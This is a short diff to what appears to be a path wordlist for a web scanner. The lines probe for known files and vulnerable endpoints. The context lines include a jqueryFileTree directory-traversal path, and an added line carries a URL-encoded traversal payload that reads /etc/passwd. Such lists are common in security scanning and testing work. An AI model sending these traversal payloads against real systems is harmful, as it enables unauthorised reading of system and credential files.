@@ -15,3 +15,5 @@
 /hrm/hrm_e9/orgChart/js/jquery/plugins/jqueryFileTree/connectors/jqueryFileTree.jsp?dir=/page/resource/userfile/../../
 /wp-content/plugins/all-in-one-wp-migration/readme.txt
 /wp-content/uploads/{{logname}}.log
+/{{rand_base(8)}}
+/{{proxy}}/..%2f..%2f..%2f..%2f..%2f..%2f..%2f..%2fetc%2fpasswd
